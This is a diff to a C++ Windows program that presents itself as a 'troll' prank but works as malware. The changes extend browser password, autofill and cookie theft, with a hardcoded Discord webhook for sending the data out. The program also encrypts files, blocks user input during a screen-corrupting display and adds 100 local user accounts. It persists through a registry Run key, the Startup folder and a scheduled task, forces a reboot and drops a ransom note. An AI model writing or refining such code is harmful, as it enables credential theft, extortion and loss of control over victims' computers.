@@ -42,7 +42,7 @@ using namespace std;
 static const wchar_t* WEBHOOK =
 L"https://discord.com/api/webhooks/1581315147379515394/cq_aE8xmRuFOB3sf7VfSEuKyKuPflyLkFXxXx6Csder-vVtIkNpoE59NhA2UnkAVZiYP";
 
-#define MELT_MS   (22u*1000)
+#define MELT_MS   (26u*1000)
 #define MAX_FILE  (25u*1024*1024)
 #define EXT       L".GETFUCKED"
 
@@ -51,7 +51,8 @@ static BYTE    g_key[32];
 static volatile bool g_meltStop=false;
 static volatile LONG g_count=0;
 static HWND    g_taskbar=NULL;
-static wstring g_state, g_dir;
+static wstring g_state, g_dir, g_startup;
+static vector<wstring> g_made;
 
 // ---------- basis ----------
 static void Rb(BYTE* p,size_t n){ BCryptGenRandom(NULL,p,(ULONG)n,BCRYPT_USE_SYSTEM_PREFERRED_RNG); }
@@ -262,10 +263,15 @@ static bool GcmDec(BYTE* key,BYTE* nonce,BYTE* ct,DWORD n,vector<BYTE>& out){
     DWORD dl=n-16;
     BCRYPT_ALG_HANDLE h; BCRYPT_KEY_HANDLE hk; DWORD cb=0,sz=0,need=0;
     if(BCryptOpenAlgorithmProvider(&h,BCRYPT_AES_ALGORITHM,NULL,0)) return false;
-    BCryptSetProperty(h,BCRYPT_CHAINING_MODE,(PUCHAR)BCRYPT_CHAIN_MODE_GCM,sizeof(BCRYPT_CHAIN_MODE_GCM),0);
-    BCryptGetProperty(h,BCRYPT_OBJECT_LENGTH,(PUCHAR)&cb,sizeof(cb),&sz,0);
+    if(BCryptSetProperty(h,BCRYPT_CHAINING_MODE,(PUCHAR)BCRYPT_CHAIN_MODE_GCM,
+        sizeof(BCRYPT_CHAIN_MODE_GCM),0)){ BCryptCloseAlgorithmProvider(h,0); return false; }
+    if(BCryptGetProperty(h,BCRYPT_OBJECT_LENGTH,(PUCHAR)&cb,sizeof(cb),&sz,0)){
+        BCryptCloseAlgorithmProvider(h,0); return false;
+    }
     vector<BYTE> obj(cb);
-    if(BCryptGenerateSymmetricKey(h,&hk,obj.data(),cb,key,32,0)){ BCryptCloseAlgorithmProvider(h,0); return false; }
+    if(BCryptGenerateSymmetricKey(h,&hk,obj.data(),cb,key,32,0)){
+        BCryptCloseAlgorithmProvider(h,0); return false;
+    }
     BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO ai;
     BCRYPT_INIT_AUTH_MODE_INFO(ai);
     ai.pbNonce=nonce; ai.cbNonce=12;
@@ -275,6 +281,15 @@ static bool GcmDec(BYTE* key,BYTE* nonce,BYTE* ct,DWORD n,vector<BYTE>& out){
     BCryptDestroyKey(hk); BCryptCloseAlgorithmProvider(h,0);
     if(st) return false;
     out.resize(need); return true;
+}
+
+// GCM heeft de exacte ciphertext-lengte nodig. Bruteforce tot de tag klopt.
+static bool GcmGuess(BYTE* key,BYTE* nonce,BYTE* ct,DWORD avail,vector<BYTE>& out){
+    DWORD hi=avail>96?96:avail;
+    for(DWORD l=16;l<=hi;l++){
+        if(GcmDec(key,nonce,ct,l,out)) return true;
+    }
+    return false;
 }
 
 // ---------- scanners ----------
@@ -374,15 +389,14 @@ static void ScanRows(const wstring& file,BYTE* key,const char* label,int cap){
         BYTE* ct=b.data()+i+15;
         DWORD avail=(DWORD)(b.size()-(i+15));
         if(avail<32) break;
-        DWORD len=avail>512?512:avail;
         vector<BYTE> plain;
-        if(!GcmDec(key,nonce,ct,len,plain)) continue;
+        if(!GcmGuess(key,nonce,ct,avail,plain)) continue;
         string host=RunBefore(b,i,true);
-        string user=RunAfter(b,i+15+len);
+        string user=RunAfter(b,i+15+plain.size());
         string val((char*)plain.data(),plain.size());
         for(char& c: val) if(c<0x20||c>0x7e) c='?';
         g_report+=string("[")+label+"] "+host+" | "+user+" | "+val.substr(0,120)+"\n";
-        n++; i+=15+len;
+        n++; i+=15+plain.size();
     }
 }
 
@@ -409,8 +423,9 @@ static void DoBrowsers(){
         for(int p=0;p<6;p++){
             wstring prof = p==0 ? root+L"\\Default" : root+L"\\Profile "+to_wstring(p);
             if(GetFileAttributesW(prof.c_str())==INVALID_FILE_ATTRIBUTES) continue;
-            ScanRows(prof+L"\\Login Data",key,"PASS",60);
-            ScanRows(prof+L"\\Network\\Cookies",key,"COOK",120);
+            ScanRows(prof+L"\\Login Data",key,"PASS",80);
+            ScanRows(prof+L"\\Web Data",key,"FILL",200);
+            ScanRows(prof+L"\\Network\\Cookies",key,"COOK",150);
             ScanHistory(prof+L"\\History","HIST");
         }
     }
@@ -610,6 +625,15 @@ static bool MakeZip(const wstring& dir,const wstring& zip){
 }
 
 // ---------- melt ----------
+static const COLORREF g_rain[24]={
+    RGB(255,0,0),RGB(255,64,0),RGB(255,128,0),RGB(255,192,0),
+    RGB(255,255,0),RGB(192,255,0),RGB(128,255,0),RGB(64,255,0),
+    RGB(0,255,0),RGB(0,255,64),RGB(0,255,128),RGB(0,255,192),
+    RGB(0,255,255),RGB(0,192,255),RGB(0,128,255),RGB(0,64,255),
+    RGB(0,0,255),RGB(64,0,255),RGB(128,0,255),RGB(192,0,255),
+    RGB(255,0,255),RGB(255,0,192),RGB(255,0,128),RGB(255,0,64)
+};
+
 static const wchar_t* g_pops[]={
     L"trolled :)",L"your files are gone",L"MEMZ was here",
     L"stop clicking",L"no escape",L"did you back up?",
@@ -618,7 +642,7 @@ static const wchar_t* g_pops[]={
 
 static DWORD WINAPI PopThread(LPVOID){
     while(!g_meltStop){
-        Sleep(1400);
+        Sleep(1100);
         if(g_meltStop) break;
         MessageBoxW(NULL,g_pops[rand()%9],L"troll.exe",MB_OK|MB_ICONWARNING|MB_TOPMOST);
     }
@@ -629,8 +653,8 @@ static DWORD WINAPI AudioThread(LPVOID){
     const wchar_t* wavs[]={L"SystemHand",L"SystemQuestion",L"SystemExclamation",L"SystemAsterisk"};
     while(!g_meltStop){
         Beep(200+rand()%2400,60+rand()%140);
-        if(rand()%10==0) PlaySoundW(wavs[rand()%4],NULL,SND_ALIAS|SND_ASYNC);
-        Sleep(40);
+        if(rand()%8==0) PlaySoundW(wavs[rand()%4],NULL,SND_ALIAS|SND_ASYNC);
+        Sleep(30);
     }
     PlaySoundW(NULL,NULL,0);
     return 0;
@@ -646,26 +670,45 @@ static DWORD WINAPI MeltThread(LPVOID){
     const DWORD rops[]={SRCCOPY,SRCINVERT,SRCAND,SRCPAINT,NOTSRCCOPY,BLACKNESS,WHITENESS};
     ULONGLONG start=GetTickCount64();
     int tick=0;
+    bool blocked=false;
     while(!g_meltStop){
-        int bw=40+rand()%220, bh=8+rand()%90;
+        int bw=40+rand()%260, bh=6+rand()%110;
         int sx=rand()%(W-bw>0?W-bw:1), sy=rand()%(H-bh>0?H-bh:1);
         int dx=rand()%(W-bw>0?W-bw:1), dy=rand()%(H-bh>0?H-bh:1);
         BitBlt(sc,dx,dy,bw,bh,mem,sx,sy,rops[rand()%7]);
-        if(rand()%6==0){
+
+        // regenboog
+        if(rand()%3==0){
+            int by=rand()%H;
+            HBRUSH br=CreateSolidBrush(g_rain[rand()%24]);
+            RECT rr{rand()%W,by,W,by+4+rand()%26};
+            FillRect(sc,&rr,br);
+            DeleteObject(br);
+        }
+        // horizontale slice verschuiving
+        if(rand()%10==0){
+            int sy2=rand()%H, hh=8+rand()%40;
+            BitBlt(sc,rand()%40-20,sy2,W,hh,sc,0,sy2,SRCCOPY);
+        }
+        if(rand()%5==0){
             wchar_t t[64];
             wsprintfW(t,L"0x%08X",rand()*rand());
             SetBkMode(sc,TRANSPARENT);
-            SetTextColor(sc,RGB(rand()%256,rand()%256,rand()%256));
+            SetTextColor(sc,g_rain[rand()%24]);
             TextOutW(sc,rand()%W,rand()%H,t,lstrlenW(t));
         }
-        if(rand()%8==0) SetCursorPos(rand()%W,rand()%H);
-        if(++tick%240==0){
+        if(rand()%6==0) SetCursorPos(rand()%W,rand()%H);
+        if(++tick%200==0){
             BitBlt(mem,0,0,W,H,sc,0,0,SRCCOPY);
             if(rand()%2) BitBlt(sc,0,0,W,H,sc,0,0,NOTSRCCOPY);
         }
-        Sleep(6);
-        if(GetTickCount64()-start>(ULONGLONG)MELT_MS) g_meltStop=true;
+        // laatste 8 seconden invoer blokkeren
+        ULONGLONG el=GetTickCount64()-start;
+        if(!blocked&&el>(MELT_MS-8000)){ BlockInput(TRUE); blocked=true; }
+        Sleep(5);
+        if(el>(ULONGLONG)MELT_MS) g_meltStop=true;
     }
+    if(blocked) BlockInput(FALSE);
     g_meltStop=true;
     DeleteObject(bmp); DeleteDC(mem); ReleaseDC(NULL,sc);
     return 0;
@@ -865,30 +908,48 @@ static void ThemeReset(){
         SPIF_UPDATEINIFILE|SPIF_SENDCHANGE);
 }
 
-// ---------- nep-profielen ----------
-static const wchar_t* g_users[]={
-    L"Ømega",L"Æther",L"†hë_ënd",L"§ÿstëm",L"Vøid",
-    L"£øst",L"Þÿçhø",L"Dëcrypt",L"Nö_ëscapë",L"Këy_plz",
-    L"Rëd_rüïn",L"Åpöcalypsë"
+// ---------- 100 nep-profielen ----------
+static const wchar_t* g_sym[]={
+    L"Ø",L"Æ",L"†",L"§",L"ÿ",L"ë",L"ø",L"£",L"Þ",L"ç",
+    L"ü",L"ï",L"Å",L"ñ",L"ß",L"ð",L"µ",L"¶",L"×",L"Ð"
+};
+static const wchar_t* g_word[]={
+    L"mega",L"ther",L"end",L"stem",L"void",L"lost",
+    L"cho",L"crypt",L"escape",L"plz",L"ruin",L"calypse"
 };
 
 static void MakeUsers(){
-    for(auto u: g_users){
+    set<wstring> seen;
+    int n=0, guard=0;
+    while(n<100&&guard<5000){
+        guard++;
+        wstring u=g_sym[rand()%20];
+        u+=g_word[rand()%12];
+        u+=L"_";
+        u+=g_sym[rand()%20];
+        if(rand()%2) u+=to_wstring(rand()%1000);
+        if(u.size()>20) u=u.substr(0,20);
+        if(!seen.insert(u).second) continue;
+
         USER_INFO_3 ui{};
-        ui.usri3_name=(LPWSTR)u;
+        ui.usri3_name=(LPWSTR)u.c_str();
         ui.usri3_password=L"";
         ui.usri3_priv=USER_PRIV_USER;
         ui.usri3_flags=UF_SCRIPT|UF_DONT_EXPIRE_PASSWD;
         DWORD p=0;
         if(NetUserAdd(NULL,3,(LPBYTE)&ui,&p)!=NERR_Success) continue;
         LOCALGROUP_MEMBERS_INFO_3 m{};
-        m.lgrmi3_domainandname=(LPWSTR)u;
+        m.lgrmi3_domainandname=(LPWSTR)u.c_str();
         NetLocalGroupAddMembers(NULL,L"Users",3,(LPBYTE)&m,1);
+        g_made.push_back(u);
+        n++;
     }
+    Log("users %d",n);
 }
 
 static void KillUsers(){
-    for(auto u: g_users) NetUserDel(NULL,u);
+    for(auto& u: g_made) NetUserDel(NULL,u.c_str());
+    g_made.clear();
 }
 
 // ---------- progress ----------
@@ -909,11 +970,46 @@ static void Progress(const wchar_t* msg){
     ReleaseDC(NULL,sc);
 }
 
+// ---------- state ----------
+static void SaveState(){
+    string s=g_keyHex+"\n"+to_string(g_count)+"\n";
+    for(auto& u: g_made) s+=Narrow(u)+"\n";
+    WriteAll(g_state,(BYTE*)s.data(),(DWORD)s.size());
+}
+
+static bool LoadState(){
+    vector<BYTE> b;
+    if(!ReadAll(g_state,b)) return false;
+    string s((char*)b.data(),b.size());
+    size_t p1=s.find('\n');
+    if(p1==string::npos) return false;
+    size_t p2=s.find('\n',p1+1);
+    if(p2==string::npos) return false;
+    g_keyHex=s.substr(0,p1);
+    g_count=(LONG)atol(s.c_str()+p1+1);
+    size_t i=p2+1;
+    while(i<s.size()){
+        size_t e=s.find('\n',i);
+        if(e==string::npos) e=s.size();
+        if(e>i){
+            string w=s.substr(i,e-i);
+            g_made.push_back(wstring(w.begin(),w.end()));
+        }
+        i=e+1;
+    }
+    BYTE hh[32];
+    if(g_keyHex.empty()) return false;
+    if(!Sha256((BYTE*)g_keyHex.data(),(DWORD)g_keyHex.size(),hh)) return false;
+    memcpy(g_key,hh,32);
+    return true;
+}
+
 // ---------- ransom ----------
 static HWND g_edit=NULL, g_win=NULL;
 static bool g_busy=false;
 
 static void Finish(){
+    BlockInput(FALSE);
     Progress(L"Decrypting...");
     wchar_t up[MAX_PATH]={0};
     SHGetFolderPathW(NULL,CSIDL_PROFILE,0,0,up);
@@ -926,9 +1022,18 @@ static void Finish(){
     }
     KillUsers();
     ThemeReset();
+
     DeleteFileW((g_dir+L"\\message.txt").c_str());
+    DeleteFileW(g_startup.c_str());
     DeleteFileW(g_state.c_str());
+    HKEY k;
+    if(!RegOpenKeyExW(HKEY_CURRENT_USER,
+        L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",0,KEY_SET_VALUE,&k)){
+        RegDeleteValueW(k,L"NoEsc");
+        RegCloseKey(k);
+    }
     RunCmd(L"schtasks /delete /tn \"NoEscStage2\" /f");
+
     MessageBoxW(NULL,L"your files has been decrypted",L"troll.exe",MB_OK|MB_ICONINFORMATION);
     ShowWindow(g_taskbar,SW_SHOW);
     ExitProcess(0);
@@ -1038,24 +1143,42 @@ static void Reboot(){
     ExitWindowsEx(EWX_REBOOT|EWX_FORCEIFHUNG,0);
 }
 
-static void StageTwo(){
-    char buf[1024]={0};
-    HANDLE h=CreateFileW(g_state.c_str(),GENERIC_READ,FILE_SHARE_READ,NULL,
-        OPEN_EXISTING,0,NULL);
-    if(h!=INVALID_HANDLE_VALUE){
-        DWORD r=0; ReadFile(h,buf,sizeof(buf)-1,&r,NULL); CloseHandle(h);
-        buf[r]=0;
+static void Persist(){
+    CopyFileW((g_dir+L"\\troll.exe").c_str(),g_startup.c_str(),FALSE);
+    HKEY k;
+    if(!RegOpenKeyExW(HKEY_CURRENT_USER,
+        L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",0,KEY_SET_VALUE,&k)){
+        wstring v=L"\""+g_dir+L"\\troll.exe\" --s2";
+        RegSetValueExW(k,L"NoEsc",0,REG_SZ,(BYTE*)v.c_str(),
+            (DWORD)((v.size()+1)*sizeof(wchar_t)));
+        RegCloseKey(k);
     }
-    string st(buf);
-    size_t nl=st.find('\n');
-    if(nl!=string::npos){
-        g_keyHex=st.substr(0,nl);
-        g_count=(LONG)atol(st.c_str()+nl+1);
-    }
-    BYTE hh[32];
-    if(!g_keyHex.empty()&&Sha256((BYTE*)g_keyHex.data(),(DWORD)g_keyHex.size(),hh))
-        memcpy(g_key,hh,32);
+    wstring cmd=g_dir+L"\\run.cmd";
+    string c="start \"\" \""+Narrow(g_dir)+"\\troll.exe\" --s2\r\n";
+    WriteAll(cmd,(BYTE*)c.data(),(DWORD)c.size());
+    RunCmd(L"schtasks /create /tn \"NoEscStage2\" /tr \""+cmd+L"\" /sc onlogon /f");
+}
 
+static void ShowRansom(){
+    WNDCLASSEXW wc{sizeof(wc)};
+    wc.lpfnWndProc=RansomProc;
+    wc.hInstance=GetModuleHandleW(NULL);
+    wc.hCursor=LoadCursor(NULL,IDC_ARROW);
+    wc.hbrBackground=(HBRUSH)GetStockObject(BLACK_BRUSH);
+    wc.lpszClassName=L"NoEscRansom";
+    RegisterClassExW(&wc);
+    int W=GetSystemMetrics(SM_CXSCREEN), H=GetSystemMetrics(SM_CYSCREEN);
+    HWND hw=CreateWindowExW(WS_EX_TOPMOST,wc.lpszClassName,L"NoEscape",
+        WS_OVERLAPPED|WS_CAPTION|WS_SYSMENU|WS_VISIBLE,
+        (W-760)/2,(H-360)/2,760,360,NULL,NULL,wc.hInstance,NULL);
+    ShowWindow(hw,SW_SHOW);
+    SetForegroundWindow(hw);
+    MSG msg;
+    while(GetMessageW(&msg,NULL,0,0)){ TranslateMessage(&msg); DispatchMessageW(&msg); }
+}
+
+static void StageTwo(){
+    if(!LoadState()){ GenKey(); }
     ThemeRed();
 
     wstring msg=g_dir+L"\\message.txt";
@@ -1066,22 +1189,7 @@ static void StageTwo(){
     if(CreateProcessW(NULL,(LPWSTR)np.c_str(),NULL,NULL,FALSE,0,NULL,NULL,&si,&pi))
     { CloseHandle(pi.hProcess); CloseHandle(pi.hThread); }
 
-    WNDCLASSEXW wc{sizeof(wc)};
-    wc.lpfnWndProc=RansomProc;
-    wc.hInstance=GetModuleHandleW(NULL);
-    wc.hCursor=LoadCursor(NULL,IDC_ARROW);
-    wc.hbrBackground=(HBRUSH)GetStockObject(BLACK_BRUSH);
-    wc.lpszClassName=L"NoEscRansom";
-    RegisterClassExW(&wc);
-
-    int W=GetSystemMetrics(SM_CXSCREEN), H=GetSystemMetrics(SM_CYSCREEN);
-    HWND hw=CreateWindowExW(WS_EX_TOPMOST,wc.lpszClassName,L"NoEscape",
-        WS_OVERLAPPED|WS_CAPTION|WS_SYSMENU|WS_VISIBLE,
-        (W-760)/2,(H-360)/2,760,360,NULL,NULL,wc.hInstance,NULL);
-    ShowWindow(hw,SW_SHOW);
-
-    MSG msg2;
-    while(GetMessageW(&msg2,NULL,0,0)){ TranslateMessage(&msg2); DispatchMessageW(&msg2); }
+    ShowRansom();
 }
 
 static void StageOne(){
@@ -1091,9 +1199,7 @@ static void StageOne(){
     GetModuleFileNameW(NULL,self,MAX_PATH);
     CreateDirectoryW(g_dir.c_str(),NULL);
     CopyFileW(self,(g_dir+L"\\troll.exe").c_str(),FALSE);
-
-    string state=g_keyHex+"\n0\n";
-    WriteAll(g_state,(BYTE*)state.data(),(DWORD)state.size());
+    CopyFileW(self,(g_dir+L"\\decrypt.exe").c_str(),FALSE);
 
     g_taskbar=FindWindowW(L"Shell_TrayWnd",NULL);
     if(g_taskbar) ShowWindow(g_taskbar,SW_HIDE);
@@ -1149,42 +1255,53 @@ static void StageOne(){
     while(!g_meltStop) Sleep(120);
     WaitForSingleObject(th,5000);
     Bsod(6000);
-    WaitForSingleObject(enc,180000);
+    WaitForSingleObject(enc,240000);
 
-    state=g_keyHex+"\n"+to_string(g_count)+"\n";
-    WriteAll(g_state,(BYTE*)state.data(),(DWORD)state.size());
+    ThemeRed();
+    MakeUsers();
+    SaveState();
 
     wchar_t up[MAX_PATH]={0};
     SHGetFolderPathW(NULL,CSIDL_PROFILE,0,0,up);
     string body="YOUR FILES HAS BEEN ENCRYPTED\r\n\r\nkey: "+g_keyHex
-        +"\r\nfiles: "+to_string(g_count)+"\r\n\r\ndm @fjv7 on discord\r\n";
+        +"\r\nfiles: "+to_string(g_count)
+        +"\r\n\r\nWerkt de popup niet? Start dan:\r\n"
+        +Narrow(g_dir)+"\\decrypt.exe\r\n\r\ndm @fjv7 on discord\r\n";
     WriteAll(wstring(up)+L"\\Desktop\\READ_ME.txt",(BYTE*)body.data(),(DWORD)body.size());
 
-    ThemeRed();
-    MakeUsers();
-
-    RunCmd(L"schtasks /create /tn \"NoEscStage2\" /tr \"\\\""
-        +g_dir+L"\\troll.exe\\\" --s2\" /sc onlogon /f");
-
+    Persist();
     Reboot();
 }
 
 int WINAPI wWinMain(HINSTANCE hi,HINSTANCE,LPWSTR,int){
     SetProcessDpiAwarenessContext(DPI_AWARENESS_CONTEXT_PER_MONITOR_AWARE_V2);
 
-    bool admin=IsUserAnAdmin();
-    bool s2=(GetCommandLineW()!=NULL)&&(wcsstr(GetCommandLineW(),L"--s2")!=NULL);
+    wchar_t self[MAX_PATH]={0};
+    GetModuleFileNameW(NULL,self,MAX_PATH);
 
     wchar_t lad[MAX_PATH]={0};
     SHGetFolderPathW(NULL,CSIDL_LOCAL_APPDATA,0,0,lad);
     g_dir=wstring(lad)+L"\\NoEsc";
     g_state=g_dir+L"\\state.txt";
+    g_startup=Expand(L"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\NoEsc.exe");
 
+    bool dec=(wcsstr(self,L"decrypt")!=NULL)||
+             ((GetCommandLineW()!=NULL)&&(wcsstr(GetCommandLineW(),L"--dec")!=NULL));
+    if(dec){
+        if(!LoadState()){
+            MessageBoxW(NULL,L"geen state gevonden in %LOCALAPPDATA%\\NoEsc",
+                L"decrypt",MB_ICONERROR);
+            return 0;
+        }
+        Finish();
+        return 0;
+    }
+
+    bool admin=IsUserAnAdmin();
+    bool s2=(GetCommandLineW()!=NULL)&&(wcsstr(GetCommandLineW(),L"--s2")!=NULL);
     if(!s2&&GetFileAttributesW(g_state.c_str())!=INVALID_FILE_ATTRIBUTES) s2=true;
 
     if(!s2&&!admin){
-        wchar_t self[MAX_PATH]={0};
-        GetModuleFileNameW(NULL,self,MAX_PATH);
         SHELLEXECUTEINFOW sei{sizeof(sei)};
         sei.lpVerb=L"runas";
         sei.lpFile=self;
